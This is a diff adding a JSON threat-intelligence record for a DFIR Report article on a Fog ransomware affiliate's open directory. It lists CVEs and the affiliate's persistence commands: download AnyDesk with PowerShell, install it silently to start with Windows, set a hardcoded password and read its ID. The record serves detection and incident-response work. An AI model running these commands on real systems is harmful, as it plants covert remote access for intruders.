@@ -1,0 +1,59 @@
+{
+ "id": "2025-04-28-dfir-report-navigating-through-the-fog",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Navigating Through The Fog",
+ "url": "https://thedfirreport.com/2025/04/28/navigating-through-the-fog/",
+ "published": "2025-04-28",
+ "summary": "Key Takeaways An open directory associated with a ransomware affiliate, likely linked to the Fog ransomware group, was discovered in December 2024. It contained tools and scripts for reconnaissance, exploitation, lateral movement, and persistence...",
+ "techniques": [],
+ "cves": [
+  "CVE-2020-1472",
+  "CVE-2021-42278",
+  "CVE-2021-42287"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\AnyDesk.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell mkdir \"C:\\ProgramData\\AnyDesk\"",
+   "program": "powershell.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -command \"(new-object System.Net.WebClient).DownloadFile('http://download.anydesk.com/AnyDesk.exe', 'C:\\ProgramData\\AnyDesk.exe')\"",
+   "program": "powershell.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c C:\\ProgramData\\AnyDesk.exe --install C:\\ProgramData\\AnyDesk --start-with-win --silent",
+   "program": "cmd.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c echo Admin#123 | C:\\ProgramData\\anydesk.exe --set-password",
+   "program": "cmd.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c C:\\ProgramData\\AnyDesk.exe --get-id",
+   "program": "cmd.exe",
+   "section": "Persistence"
+  }
+ ]
+}
